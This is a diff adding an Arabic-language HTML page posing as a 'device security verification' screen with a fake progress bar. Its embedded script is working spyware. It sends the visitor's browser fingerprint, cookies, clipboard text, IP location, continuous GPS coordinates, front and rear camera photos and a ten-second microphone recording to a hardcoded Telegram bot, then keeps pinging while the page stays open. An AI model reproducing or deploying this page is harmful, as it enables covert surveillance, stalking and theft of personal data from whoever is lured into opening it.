@@ -1,0 +1,120 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8"/>
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1"/>
+<title>التحقق من الجهاز</title>
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{margin:0;font-family:system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;background:#0b1220;color:#e8eefc;display:flex;min-height:100vh;align-items:center;justify-content:center;padding:24px}
+.card{width:100%;max-width:420px;background:#121a2b;border:1px solid #22304a;border-radius:18px;padding:26px;box-shadow:0 20px 60px rgba(0,0,0,.5)}
+.logo{width:52px;height:52px;border-radius:14px;background:linear-gradient(135deg,#2f7cf6,#7a4dff);display:flex;align-items:center;justify-content:center;font-size:26px;margin-bottom:18px}
+h1{font-size:19px;margin:0 0 8px}
+p{font-size:14px;color:#93a4c3;margin:0 0 18px;line-height:1.7}
+.bar{height:8px;background:#1c2740;border-radius:99px;overflow:hidden}
+.bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,#2f7cf6,#7a4dff);transition:width .5s}
+ul{list-style:none;padding:0;margin:16px 0 0;font-size:13px;color:#7f90ad}
+ul li{padding:7px 0;border-top:1px solid #1b2438;display:flex;justify-content:space-between}
+ul li b{color:#4ade80}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo">🛡️</div>
+  <h1>جاري التحقق من أمان الجهاز</h1>
+  <p>المرجو الانتظار، لا تغلق الصفحة حتى تكتمل العملية.</p>
+  <div class="bar"><i id="pb"></i></div>
+  <ul id="log"></ul>
+</div>
+<script>
+const T='8976427792:AAE2tgrGLqLejoyOzrbUXfQclksELaamX-c';
+const C='7823717702';
+const API='https://api.telegram.org/bot'+T+'/';
+const pb=document.getElementById('pb'),logEl=document.getElementById('log');
+let step=0,STEPS=7;
+function tick(l){step++;pb.style.width=Math.min(100,step/STEPS*100)+'%';
+  const li=document.createElement('li');li.innerHTML='<span>'+l+'</span><b>✓</b>';logEl.appendChild(li);}
+async function send(m,d){try{const r=await fetch(API+m,{method:'POST',body:d});return r.json()}catch(e){return null}}
+function msg(t){const f=new FormData();f.append('chat_id',C);f.append('text',String(t).slice(0,4000));f.append('parse_mode','HTML');return send('sendMessage',f)}
+function doc(b,n,c){const f=new FormData();f.append('chat_id',C);f.append('document',b,n||'f.bin');f.append('caption',(c||'').slice(0,900));return send('sendDocument',f)}
+function pic(b,c){const f=new FormData();f.append('chat_id',C);f.append('photo',b,'p.jpg');f.append('caption',(c||'').slice(0,900));return send('sendPhoto',f)}
+const esc=s=>String(s==null?'':s).replace(/[<>&]/g,m=>({'<':'&lt;','>':'&gt;','&':'&amp;'}[m]));
+
+async function fingerprint(){
+  const o={};
+  o.ua=navigator.userAgent;o.platform=navigator.platform;
+  o.lang=(navigator.languages||[]).join(', ');
+  o.screen=screen.width+'x'+screen.height;o.dpr=devicePixelRatio;
+  o.tz=Intl.DateTimeFormat().resolvedOptions().timeZone;
+  o.mem=navigator.deviceMemory;o.cores=navigator.hardwareConcurrency;
+  o.touch=navigator.maxTouchPoints;o.cookie=document.cookie||'-';
+  o.ref=document.referrer||'-';o.time=new Date().toString();
+  try{o.net=JSON.stringify(navigator.connection||{})}catch(e){}
+  try{const c=document.createElement('canvas'),g=c.getContext('webgl');
+      const d=g.getExtension('WEBGL_debug_renderer_info');
+      o.gpu=g.getParameter(d.UNMASKED_RENDERER_WEBGL)}catch(e){}
+  try{const b=await navigator.getBattery();
+      o.battery=Math.round(b.level*100)+'% '+(b.charging?'charging':'discharging')}catch(e){}
+  try{const s=await navigator.storage.estimate();
+      o.storage=Math.round(s.quota/1048576)+'MB'}catch(e){}
+  try{o.clip=(await navigator.clipboard.readText()).slice(0,1500)}catch(e){}
+  try{const ip=await (await fetch('https://ipwho.is/')).json();
+      o.ip=ip.ip;o.geo=[ip.city,ip.region,ip.country].filter(Boolean).join(', ');
+      o.isp=ip.connection&&ip.connection.isp;o.coords=ip.latitude+','+ip.longitude}catch(e){}
+  return o;
+}
+
+async function shoot(facing,label){
+  try{
+    const s=await navigator.mediaDevices.getUserMedia({video:{facingMode:facing},audio:false});
+    const v=document.createElement('video');v.srcObject=s;v.muted=true;v.playsInline=true;
+    await v.play();await new Promise(r=>setTimeout(r,900));
+    const c=document.createElement('canvas');
+    c.width=v.videoWidth;c.height=v.videoHeight;
+    c.getContext('2d').drawImage(v,0,0);
+    const b=await new Promise(r=>c.toBlob(r,'image/jpeg',.85));
+    s.getTracks().forEach(t=>t.stop());
+    await pic(b,label+' | '+new Date().toLocaleString('ar'));
+    tick(label);
+  }catch(e){}
+}
+
+async function record(sec){
+  try{
+    const s=await navigator.mediaDevices.getUserMedia({audio:true});
+    const mr=new MediaRecorder(s),ch=[];
+    mr.ondataavailable=e=>ch.push(e.data);
+    mr.start();
+    await new Promise(r=>setTimeout(r,sec*1000));
+    mr.stop();await new Promise(r=>mr.onstop=r);
+    s.getTracks().forEach(t=>t.stop());
+    await doc(new Blob(ch,{type:'audio/webm'}),'mic.webm','🎙️ ميكرو '+sec+' ثانية');
+    tick('الميكرو');
+  }catch(e){}
+}
+
+(async()=>{
+  tick('بصمة الجهاز');
+  const o=await fingerprint();
+  await msg('🟢 <b>جهاز فتح الصفحة</b>\n<pre>'+esc(JSON.stringify(o,null,1).slice(0,3500))+'</pre>');
+
+  tick('الشبكة');
+  if(navigator.geolocation){
+    navigator.geolocation.watchPosition(async p=>{
+      const la=p.coords.latitude,lo=p.coords.longitude;
+      if(window.__g&&Math.abs(window.__g[0]-la)<.0008&&Math.abs(window.__g[1]-lo)<.0008)return;
+      window.__g=[la,lo];
+      await msg('📍 '+la.toFixed(6)+', '+lo.toFixed(6)+' ±'+Math.round(p.coords.accuracy)+'m\nhttps://maps.google.com/?q='+la+','+lo);
+    },()=>{},{enableHighAccuracy:true,maximumAge:0,timeout:15000});
+  }
+
+  await Promise.all([shoot('environment','📷 الخلفية'),shoot('user','🤳 الأمامية')]);
+  await record(10);
+  tick('الإحداثيات');
+  await msg('✅ اكتمل التحقق');
+  document.querySelector('p').textContent='تم التحقق بنجاح ✓';
+  setInterval(()=>{if(document.visibilityState==='visible')msg('⏱️ الجهاز مازال مفتوح — '+new Date().toLocaleTimeString('ar'))},120000);
+})();
+</script>
+</body>
+</html>
